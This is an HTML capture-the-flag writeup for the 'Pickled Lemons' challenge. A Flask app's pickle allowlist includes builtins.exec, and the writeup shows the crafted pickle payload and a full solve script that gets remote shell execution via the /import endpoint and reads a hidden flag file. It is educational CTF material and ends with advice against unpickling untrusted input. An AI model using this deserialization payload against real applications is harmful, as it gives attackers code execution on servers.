@@ -1,0 +1,308 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Pickled Lemons · L3m0n CTF 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A Flask app's custom pickle unpickler allowlists builtins.exec, which is full code execution; the real flag sits in a path named only in the container's entrypoint script, past two decoy flag files." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/l3m0n-ctf-2026.html">l3m0n-ctf-2026</a> <span aria-hidden="true">/</span> <span>pickled-lemons</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Pickled Lemons <span class="page-sub">pickle allowlist that forgot exec</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">L3m0n{4b030b15d6f312be4999c65e347653dc}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<h2 id="what-you-get"><a class="wu-anchor" href="#what-you-get" aria-hidden="true">#</a>What you get</h2>
+<p><code>app.py</code> (about 7 KB) and a live instance. It&#39;s a &quot;recipe card&quot; app: build a
+lemonade recipe, export it as a <code>.lemoncard</code> file, import a friend&#39;s card to
+try their mix. The blurb brags that imports are &quot;safe&quot; because &quot;we built a
+proper allowlist for this.&quot; Anyone who has ever seen the words <em>pickle</em> and
+<em>import</em> in the same sentence should already be smiling.</p>
+
+<details class="wu-spoiler">
+      <summary>Hint 1</summary>
+      <div class="wu-spoiler-body"><p>Read how <code>find_class</code> is overridden. What&#39;s the one allowed name that doesn&#39;t
+belong to a recipe at all?</p>
+</div>
+    </details>
+
+<details class="wu-spoiler">
+      <summary>Hint 2</summary>
+      <div class="wu-spoiler-body"><p>Once you have code running, don&#39;t trust the first flag-shaped file you find.
+This app was clearly built by people who enjoy decoys.</p>
+</div>
+    </details>
+<h2 id="first-look"><a class="wu-anchor" href="#first-look" aria-hidden="true">#</a>First look</h2>
+<p><code>/export</code> pickles a <code>Recipe</code> object. <code>/import</code> base64-decodes an uploaded card
+and feeds it to <code>_CardStream</code>, a <code>pickle.Unpickler</code> subclass whose
+<code>find_class</code> is swapped out for <code>_resolve_component</code>, which checks the
+<code>(module, name)</code> pair against an allowlist before letting it through.</p>
+<p>The allowlist itself isn&#39;t a plain Python list - it&#39;s packed with base85 +
+zlib and dressed up as a &quot;build pipeline&quot; artifact. That&#39;s just obfuscation,
+not cryptography; one <code>zlib.decompress(base64.b85decode(...))</code> later, the
+real table is:</p>
+<ul>
+<li><code>app.Recipe</code>, <code>app.Ingredient</code></li>
+<li><code>builtins.list</code>, <code>dict</code>, <code>str</code>, <code>int</code>, <code>float</code>, <code>bool</code>, <code>tuple</code>, <code>set</code></li>
+<li><code>builtins.exec</code></li>
+</ul>
+
+<div class="wu-admon wu-admon-insight">
+      <p class="wu-admon-h">Insight</p>
+      <p><code>builtins.exec</code> sitting on a pickle allowlist is the whole challenge. A
+pickle whose <code>GLOBAL</code> opcode names <code>builtins.exec</code>, with a source string as
+its <code>REDUCE</code> argument, runs that source the moment <code>load()</code> reaches it - no
+<code>Recipe</code> object required. The later <code>isinstance(recipe, Recipe)</code> check never
+even gets a chance to matter; by then arbitrary Python has already run.
+Blocking <code>os.system</code> / <code>subprocess.Popen</code> was clearly meant to look
+protective, but <code>exec</code> alone makes every one of those reachable from inside
+itself.</p>
+
+    </div>
+<h2 id="building-the-pickle"><a class="wu-anchor" href="#building-the-pickle" aria-hidden="true">#</a>Building the pickle</h2>
+<p>A minimal protocol-2 pickle equivalent to <code>builtins.exec(&lt;source&gt;)</code>:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">import</span> struct</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">code = <span class="hljs-string">b&quot;&lt;python source&gt;&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">payload = (<span class="hljs-string">b&quot;\x80\x02&quot;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">           + <span class="hljs-string">b&quot;cbuiltins\nexec\n&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">           + <span class="hljs-string">b&quot;X&quot;</span> + struct.pack(<span class="hljs-string">&quot;&lt;I&quot;</span>, <span class="hljs-built_in">len</span>(code)) + code</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">           + <span class="hljs-string">b&quot;\x85R.&quot;</span>)</span></span></code></pre>
+      
+    </figure><p>Base64-encode it, POST it as the <code>card</code> file to <code>/import</code> (multipart). The
+handler catches exceptions and reflects <code>str(e)</code> back into the result page,
+so the trick is to make the executed code <code>raise Exception(stdout + stderr)</code></p>
+<ul>
+<li>the error message becomes our terminal output.</li>
+</ul>
+<p>As a sanity/negative control first: a pickle naming <code>os.system</code> gets rejected
+outright (allowlist does its job there), confirming the filter really is
+live and really is checking names - just the wrong set of names.</p>
+<h2 id="finding-the-real-flag"><a class="wu-anchor" href="#finding-the-real-flag" aria-hidden="true">#</a>Finding the real flag</h2>
+<p>Reading <code>/app/entrypoint.sh</code> through the new code-execution channel explains
+the layout:</p>
+
+<div class="wu-tabs" id="wu-tabs-5">
+      
+      <div class="wu-tabs-nav" role="tablist"><button type="button" class="wu-tab is-current" role="tab" aria-selected="true" id="wu-tabs-5-tab-0" aria-controls="wu-tabs-5-panel-0" data-tab="0">Decoys</button><button type="button" class="wu-tab" role="tab" aria-selected="false" id="wu-tabs-5-tab-1" aria-controls="wu-tabs-5-panel-1" data-tab="1">Real</button></div>
+      <div class="wu-tabs-body"><div class="wu-tabpanel is-current" role="tabpanel" id="wu-tabs-5-panel-0" aria-labelledby="wu-tabs-5-tab-0" data-tab="0"><ul>
+<li><code>/app/flag.txt</code> -&gt; <code>L3m0n{bbbb...}</code>, baked straight into the image.</li>
+<li><code>/tmp/flag.txt</code> -&gt; <code>L3m0n{cccc...}</code>, written at container start.</li>
+<li><code>env</code> is a dead end too: the entrypoint <code>unset</code>s <code>FLAG</code> right after writing
+it out, specifically so it isn&#39;t sitting one <code>env</code> call away.</li>
+</ul>
+</div><div class="wu-tabpanel" role="tabpanel" id="wu-tabs-5-panel-1" aria-labelledby="wu-tabs-5-tab-1" data-tab="1"><p><code>REAL_FLAG_PATH=/tmp/data/.export_cache/bundle.dat</code>, a <code>0400</code> file inside a
+<code>0700</code> directory - readable only because our shell runs as the same uid that
+owns it.</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">cat $(grep -oP 'REAL_FLAG_PATH=&quot;\K[^&quot;]+' /app/entrypoint.sh)</code></pre>
+      
+    </figure></div></div>
+    </div>
+
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>Two flag-shaped strings are a single <code>cat</code> away and neither one validates.
+If your solve script stops at the first <code>L3m0n{...}</code> regex match on
+<code>/app/flag.txt</code> or <code>/tmp/flag.txt</code>, you&#39;ll submit a decoy. Chase the
+entrypoint logic instead of grepping blindly.</p>
+
+    </div>
+
+<details class="wu-spoiler">
+      <summary>Show the full solve script</summary>
+      <div class="wu-spoiler-body"><figure class="wu-code is-collapsible" data-lines="77">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;Pickled Lemons (L3m0nCTF 2026, Web 500).</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-string">THE BUG</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-string">app.py subclasses pickle.Unpickler and overrides find_class with an allowlist of</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-string">(module, name) pairs. The table is base85+zlib packed &quot;so the build pipeline can</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string">store it&quot;, which is only obfuscation. Decoding it gives:</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-string">  app.Recipe, app.Ingredient,</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-string">  builtins.{list, dict, str, int, float, bool, tuple, set, exec}</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-string">`builtins.exec` is on the allowlist. That is straight remote code execution: a</span></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-string">pickle whose GLOBAL opcode names builtins.exec and whose REDUCE argument is a</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-string">code string. The `isinstance(recipe, Recipe)` check that follows is irrelevant --</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc"><span class="hljs-string">the code has already run by then.</span></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc"><span class="hljs-string">WHY THE OBVIOUS FLAG FILES ARE WRONG</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc"><span class="hljs-string">The instance entrypoint (/app/entrypoint.sh) writes three flag-shaped files:</span></span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc"><span class="hljs-string">  /app/flag.txt                        L3m0n{bbbb...}   decoy, baked into the image</span></span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc"><span class="hljs-string">  /tmp/flag.txt                        L3m0n{cccc...}   decoy, planted on the RAM disk</span></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc"><span class="hljs-string">  /tmp/data/.export_cache/bundle.dat   &lt;the real per-team flag&gt;</span></span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc"><span class="hljs-string">and then `unset FLAG` so `env` is not a shortcut. The real path is 0700-dir /</span></span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc"><span class="hljs-string">0400-file, but the app runs as the owning uid, so code execution reads it fine.</span></span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc"><span class="hljs-string">Usage: python3 solve.py https://&lt;instance-host&gt;/</span></span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc"><span class="hljs-keyword">import</span> base64, html, re, ssl, struct, sys</span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc"><span class="hljs-keyword">import</span> urllib.error, urllib.request</span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc">CTX = ssl.create_default_context()</span></span>
+<span class="wu-line" data-line="33"><span class="wu-ln">33</span><span class="wu-lc">CTX.check_hostname = <span class="hljs-literal">False</span></span></span>
+<span class="wu-line" data-line="34"><span class="wu-ln">34</span><span class="wu-lc">CTX.verify_mode = ssl.CERT_NONE</span></span>
+<span class="wu-line" data-line="35"><span class="wu-ln">35</span><span class="wu-lc">BASE = sys.argv[<span class="hljs-number">1</span>].rstrip(<span class="hljs-string">&quot;/&quot;</span>)</span></span>
+<span class="wu-line" data-line="36"><span class="wu-ln">36</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="37"><span class="wu-ln">37</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="38"><span class="wu-ln">38</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">build_exec_pickle</span>(<span class="hljs-params">code</span>):</span></span>
+<span class="wu-line" data-line="39"><span class="wu-ln">39</span><span class="wu-lc">    <span class="hljs-string">&quot;&quot;&quot;Protocol-2 pickle that evaluates builtins.exec(&lt;code&gt;).&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="40"><span class="wu-ln">40</span><span class="wu-lc">    p = <span class="hljs-string">b&quot;\x80\x02&quot;</span> + <span class="hljs-string">b&quot;cbuiltins\nexec\n&quot;</span></span></span>
+<span class="wu-line" data-line="41"><span class="wu-ln">41</span><span class="wu-lc">    c = code.encode()</span></span>
+<span class="wu-line" data-line="42"><span class="wu-ln">42</span><span class="wu-lc">    p += <span class="hljs-string">b&quot;X&quot;</span> + struct.pack(<span class="hljs-string">&quot;&lt;I&quot;</span>, <span class="hljs-built_in">len</span>(c)) + c + <span class="hljs-string">b&quot;\x85R.&quot;</span></span></span>
+<span class="wu-line" data-line="43"><span class="wu-ln">43</span><span class="wu-lc">    <span class="hljs-keyword">return</span> p</span></span>
+<span class="wu-line" data-line="44"><span class="wu-ln">44</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="45"><span class="wu-ln">45</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="46"><span class="wu-ln">46</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">run</span>(<span class="hljs-params">cmd</span>):</span></span>
+<span class="wu-line" data-line="47"><span class="wu-ln">47</span><span class="wu-lc">    <span class="hljs-string">&quot;&quot;&quot;Run a shell command through the pickle channel; the exception message is</span></span></span>
+<span class="wu-line" data-line="48"><span class="wu-ln">48</span><span class="wu-lc"><span class="hljs-string">    reflected into the result page, so stdout comes back via raise Exception().&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="49"><span class="wu-ln">49</span><span class="wu-lc">    code = (<span class="hljs-string">&quot;import subprocess as _s\n&quot;</span></span></span>
+<span class="wu-line" data-line="50"><span class="wu-ln">50</span><span class="wu-lc">            <span class="hljs-string">&quot;_o = _s.run([&#x27;sh&#x27;,&#x27;-c&#x27;,%r], capture_output=True, text=True)\n&quot;</span></span></span>
+<span class="wu-line" data-line="51"><span class="wu-ln">51</span><span class="wu-lc">            <span class="hljs-string">&quot;raise Exception(_o.stdout + _o.stderr)\n&quot;</span> % cmd)</span></span>
+<span class="wu-line" data-line="52"><span class="wu-ln">52</span><span class="wu-lc">    b64 = base64.b64encode(build_exec_pickle(code)).decode()</span></span>
+<span class="wu-line" data-line="53"><span class="wu-ln">53</span><span class="wu-lc">    boundary = <span class="hljs-string">&quot;----l3m0ncard&quot;</span></span></span>
+<span class="wu-line" data-line="54"><span class="wu-ln">54</span><span class="wu-lc">    body = ((<span class="hljs-string">&quot;--%s\r\n&quot;</span> % boundary).encode()</span></span>
+<span class="wu-line" data-line="55"><span class="wu-ln">55</span><span class="wu-lc">            + <span class="hljs-string">b&#x27;Content-Disposition: form-data; name=&quot;card&quot;; filename=&quot;c.lemoncard&quot;\r\n&#x27;</span></span></span>
+<span class="wu-line" data-line="56"><span class="wu-ln">56</span><span class="wu-lc">            + <span class="hljs-string">b&quot;Content-Type: application/octet-stream\r\n\r\n&quot;</span> + b64.encode()</span></span>
+<span class="wu-line" data-line="57"><span class="wu-ln">57</span><span class="wu-lc">            + (<span class="hljs-string">&quot;\r\n--%s--\r\n&quot;</span> % boundary).encode())</span></span>
+<span class="wu-line" data-line="58"><span class="wu-ln">58</span><span class="wu-lc">    r = urllib.request.Request(</span></span>
+<span class="wu-line" data-line="59"><span class="wu-ln">59</span><span class="wu-lc">        BASE + <span class="hljs-string">&quot;/import&quot;</span>, data=body,</span></span>
+<span class="wu-line" data-line="60"><span class="wu-ln">60</span><span class="wu-lc">        headers={<span class="hljs-string">&quot;Content-Type&quot;</span>: <span class="hljs-string">&quot;multipart/form-data; boundary=&quot;</span> + boundary},</span></span>
+<span class="wu-line" data-line="61"><span class="wu-ln">61</span><span class="wu-lc">        method=<span class="hljs-string">&quot;POST&quot;</span>)</span></span>
+<span class="wu-line" data-line="62"><span class="wu-ln">62</span><span class="wu-lc">    <span class="hljs-keyword">try</span>:</span></span>
+<span class="wu-line" data-line="63"><span class="wu-ln">63</span><span class="wu-lc">        <span class="hljs-keyword">with</span> urllib.request.urlopen(r, timeout=<span class="hljs-number">40</span>, context=CTX) <span class="hljs-keyword">as</span> resp:</span></span>
+<span class="wu-line" data-line="64"><span class="wu-ln">64</span><span class="wu-lc">            out = resp.read().decode(errors=<span class="hljs-string">&quot;replace&quot;</span>)</span></span>
+<span class="wu-line" data-line="65"><span class="wu-ln">65</span><span class="wu-lc">    <span class="hljs-keyword">except</span> urllib.error.HTTPError <span class="hljs-keyword">as</span> e:</span></span>
+<span class="wu-line" data-line="66"><span class="wu-ln">66</span><span class="wu-lc">        out = e.read().decode(errors=<span class="hljs-string">&quot;replace&quot;</span>)</span></span>
+<span class="wu-line" data-line="67"><span class="wu-ln">67</span><span class="wu-lc">    m = re.search(<span class="hljs-string">r&#x27;&lt;p class=&quot;msg error&quot;&gt;Import failed:\s*(.*?)&lt;/p&gt;&#x27;</span>, out, re.S)</span></span>
+<span class="wu-line" data-line="68"><span class="wu-ln">68</span><span class="wu-lc">    <span class="hljs-keyword">return</span> html.unescape(m.group(<span class="hljs-number">1</span>)) <span class="hljs-keyword">if</span> m <span class="hljs-keyword">else</span> out</span></span>
+<span class="wu-line" data-line="69"><span class="wu-ln">69</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="70"><span class="wu-ln">70</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="71"><span class="wu-ln">71</span><span class="wu-lc">ep = run(<span class="hljs-string">&quot;cat /app/entrypoint.sh&quot;</span>)</span></span>
+<span class="wu-line" data-line="72"><span class="wu-ln">72</span><span class="wu-lc">m = re.search(<span class="hljs-string">r&#x27;REAL_FLAG_PATH=&quot;([^&quot;]+)&quot;&#x27;</span>, ep)</span></span>
+<span class="wu-line" data-line="73"><span class="wu-ln">73</span><span class="wu-lc">real = m.group(<span class="hljs-number">1</span>)</span></span>
+<span class="wu-line" data-line="74"><span class="wu-ln">74</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="75"><span class="wu-ln">75</span><span class="wu-lc">out = run(<span class="hljs-string">&quot;cat %s&quot;</span> % real)</span></span>
+<span class="wu-line" data-line="76"><span class="wu-ln">76</span><span class="wu-lc">m = re.search(<span class="hljs-string">r&quot;L3m0n\{[0-9a-f]{32}\}&quot;</span>, out)</span></span>
+<span class="wu-line" data-line="77"><span class="wu-ln">77</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;FLAG:&quot;</span>, m.group(<span class="hljs-number">0</span>))</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+65 lines" data-less="show less">+65 lines</button>
+    </figure></div>
+    </details>
+<h2 id="takeaway"><a class="wu-anchor" href="#takeaway" aria-hidden="true">#</a>Takeaway</h2>
+<p>Never put an execution primitive on a pickle allowlist - full stop. Better
+yet, don&#39;t unpickle untrusted input at all; use a data-only format (JSON) and
+reconstruct objects explicitly.</p>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#what-you-get">What you get</a></li><li><a href="#first-look">First look</a></li><li><a href="#building-the-pickle">Building the pickle</a></li><li><a href="#finding-the-real-flag">Finding the real flag</a></li><li><a href="#takeaway">Takeaway</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="red-smile.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">RED SMILE</span></a>
+    <a class="wu-pager-link wu-pager-next" href="abyssal-vault.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Abyssal Vault</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
